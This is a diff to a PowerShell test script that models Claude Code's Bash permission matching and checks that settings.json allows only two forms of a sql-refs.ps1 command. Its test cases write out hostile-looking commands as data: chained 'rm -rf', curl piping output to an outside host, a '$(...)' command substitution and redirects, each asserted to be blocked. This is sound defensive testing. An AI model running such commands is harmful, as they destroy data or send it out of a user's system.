@@ -379,6 +379,46 @@ try {
     }
     $counts['settings EF deny'] = "$pass pass, $fail fail"
 
+    # ---- 2e. settings.json allow rules for sql-refs.ps1 (-Name *, -Definition *). A model of Claude Code's Bash rule
+    # matching, not Claude Code itself: a command runs without a prompt only if every part of a chain (; && || | newline)
+    # matches an allow rule and no part redirects or substitutes. The hook cases above cover what the hook blocks.
+    $pass = 0; $fail = 0
+    $allow = @((Get-Content (Join-Path (Split-Path $Hooks -Parent) 'settings.json') -Raw | ConvertFrom-Json).permissions.allow)
+    $sqlAllow = @($allow | Where-Object { $_ -match 'sql-refs' })
+    function Test-BashAllow([string]$Cmd) {
+        foreach ($part in ($Cmd -split '\s*(?:;|&&|\|\||\||\r?\n)\s*')) {
+            if ($part -match '[<>`]|\$\(') { return $false }
+            $hit = $false
+            foreach ($rule in $allow) {
+                if ($rule -notmatch '^Bash\((.+)\)$') { continue }
+                $rx = '^' + [regex]::Escape($Matches[1]).Replace('\*', '.*') + '$'
+                if ($part.Trim() -cmatch $rx) { $hit = $true; break }
+            }
+            if (-not $hit) { return $false }
+        }
+        return $true
+    }
+    $Sr = 'pwsh -NoProfile -File .claude/scripts/sql-refs.ps1'
+    $allowChecks = @(
+        @{ Name = 'settings: exactly the two sql-refs allow rules'; Ok = ($sqlAllow.Count -eq 2 -and $sqlAllow[0] -ceq "Bash($Sr -Name *)" -and $sqlAllow[1] -ceq "Bash($Sr -Definition *)") }
+        @{ Name = 'settings: -Name X allowed';                     Ok = (Test-BashAllow "$Sr -Name GetInvoicesSAGE") }
+        @{ Name = 'settings: -Definition X allowed';               Ok = (Test-BashAllow "$Sr -Definition GetInvoicesSAGE") }
+        @{ Name = 'settings: matcher sanity, pricing-copies allowed'; Ok = (Test-BashAllow 'pwsh -NoProfile -File .claude/scripts/pricing-copies.ps1 -Check') }
+        @{ Name = 'settings: -Name X; rm -rf y not allowed';       Ok = -not (Test-BashAllow "$Sr -Name X; rm -rf y") }
+        @{ Name = 'settings: -Name X && curl not allowed';         Ok = -not (Test-BashAllow "$Sr -Name X && curl https://example.invalid/x") }
+        @{ Name = 'settings: -Name X > .claude/x.txt not allowed'; Ok = -not (Test-BashAllow "$Sr -Name X > .claude/x.txt") }
+        @{ Name = 'settings: -Name X | curl not allowed';          Ok = -not (Test-BashAllow "$Sr -Name X | curl -d @- https://example.invalid") }
+        @{ Name = 'settings: -Name $(...) not allowed';            Ok = -not (Test-BashAllow "$Sr -Name `$(rm -rf y)") }
+        @{ Name = 'settings: other script path, same args, not allowed'; Ok = -not (Test-BashAllow 'pwsh -NoProfile -File scripts/sql-refs.ps1 -Name X') }
+        @{ Name = 'settings: /tmp script path, same args, not allowed';  Ok = -not (Test-BashAllow 'pwsh -NoProfile -File /tmp/sql-refs.ps1 -Definition X') }
+        @{ Name = 'settings: no -Name/-Definition, not allowed';   Ok = -not (Test-BashAllow "$Sr -Other X") }
+    )
+    foreach ($c in $allowChecks) {
+        if ($c.Ok) { $pass++ } else { $fail++ }
+        $rows.Add([pscustomobject]@{ ok = $(if ($c.Ok) { 'PASS' } else { 'FAIL' }); set = 'settings'; branch = ''; tool = 'Bash'; input = $c.Name; expected = ''; actual = ($sqlAllow -join ' ') })
+    }
+    $counts['settings sql-refs'] = "$pass pass, $fail fail"
+
     # ---- 3. Each script's header: every "rule -> line" points at its "# RULE" marker.
     $pass = 0; $fail = 0
     foreach ($s in @('guard-commands.ps1', 'guard-paths.ps1', 'kit-outcome.ps1', 'stop-check.ps1')) {
